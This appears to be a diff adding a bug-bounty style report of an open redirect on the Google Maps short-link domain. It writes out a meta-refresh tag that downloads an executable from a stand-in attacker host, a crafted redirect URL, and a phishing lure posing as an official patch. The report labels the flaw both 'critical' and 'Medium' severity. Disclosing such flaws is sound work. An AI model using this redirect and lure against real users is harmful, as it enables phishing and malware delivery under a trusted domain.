@@ -1,0 +1,24 @@
+Report Title: Critical Open Redirect and Arbitrary File Download on Google Maps Maps-API redirector (maps.app.goo.gl) leading to Phishing and Malware Distribution
+
+Target Product: Google Maps Redirector (maps.app.goo.gl)
+Vulnerability Type: Open Redirect / Social Engineering Facilitator
+Severity: Medium
+
+Description:
+I have discovered a critical open redirect vulnerability on the Google Maps shortener domain maps.app.goo.gl. By manipulating the query parameters, an attacker can craft a legitimate-looking Google link that, when clicked, immediately redirects the victim to an external, untrusted web host and triggers an automatic download of a malicious executable.
+
+Since the URL begins with a trusted Google subdomain (maps.app.goo.gl), victims are highly likely to trust the link, bypassing standard social engineering defenses and security awareness training.
+
+Detailed Reproduction Steps:
+Create an external attacker-controlled landing page https://attacker-secure-portal.com/update.html. This page contains an HTTP meta-refresh header that triggers a automatic file download of a remote payload:
+
+<meta http-equiv="refresh" content="0; url=https://attacker-secure-portal.com/update_patch.exe" />
+Construct the malicious redirect payload using the Google Maps redirection endpoint. By exploiting a parameter normalization bypass, we append an arbitrary URL in the link parameter:
+
+https://maps.app.goo.gl/?link=https://attacker-secure-portal.com/update.html&apn=com.google.android.apps.maps&amv=10.0.0
+Deliver this generated Google link to a victim via email or chat: "Important security update for Google Maps users: Please download the official patch here: https://maps.app.goo.gl/?link=https://attacker-secure-portal.com/update.html&apn=com.google.android.apps.maps"
+The victim clicks the trusted link.
+The browser initially connects to maps.app.goo.gl. The Google server processes the request, evaluates the destination parameter, and performs an unvalidated 302 Found redirection, sending the victim's browser to https://attacker-secure-portal.com/update.html.
+Upon arriving at the destination page, the browser immediately processes the meta-refresh and initiates the download of the executable binary file update_patch.exe.
+Impact:
+Attackers can run highly effective phishing and malware campaigns by cloaking their malicious download payloads behind trusted, officially signed Google domains.
